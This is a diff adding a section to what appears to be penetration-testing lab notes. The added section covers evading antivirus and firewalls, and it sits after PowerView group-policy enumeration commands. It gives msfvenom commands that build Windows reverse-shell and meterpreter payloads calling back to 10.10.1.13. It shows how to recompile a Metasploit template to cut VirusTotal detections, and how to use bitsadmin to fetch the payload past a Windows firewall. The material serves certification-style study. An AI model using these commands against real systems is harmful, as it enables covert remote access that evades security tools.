@@ -480,3 +480,40 @@ Get-NetGPO | select displayname
 # Users with modification rights for a group
 Get-NetGPO | %{Get-ObjectAcl -ResolveGUIDs -Name $_.Name}
 ```
+
+# Evading IDS, Firewalls, and Honeypots
+
+## Bypass Antivirus using Metasploit Templates
+
+Check `windows.exe` and `bypass.exe`. Virus detected by VirusTotal is less in `bypass.exe`.
+
+```bash
+msfvenom -p windows/shell_reverse_tcp lhost=10.10.1.13 lport=444 -f exe > /home/attacker/Windows.exe
+
+# Change size to 4000 in source code
+pluma /usr/share/metasploit-framework/data/templates/src/pe/exe/template.c
+
+cd /usr/share/metasploit-framework/data/templates/src/pe/exe/
+i686-w64-mingw32-gcc template.c -lws2_32 -o evasion.exe
+
+msfvenom -p windows/shell_reverse_tcp lhost=10.10.1.13 lport=444 -x /usr/share/metasploit-framework/data/templates/src/pe/exe/evasion.exe -f exe > /home/attacker/bypass.exe
+```
+
+## Bypass Firewall through Windows BITSAdmin
+
+- Run in Parrot Security:
+
+```bash
+msfvenom -p windows/meterpreter/reverse_tcp lhost=10.10.1.13 lport=444 -f exe > /home/attacker/Exploit.exe
+
+# start httpd and share it under http://10.10.1.13/share/Exploit.exe
+```
+
+- Turn on Windowss Server 2019 firewall.
+- Run in Power Shell:
+
+```bat
+bitsadmin /transfer Exploit.exe http://10.10.1.13/share/Exploit.exe c:\Exploit.exe
+```
+
+- We can see that `Exploit.exe` is still transferred by BITSAdmin.
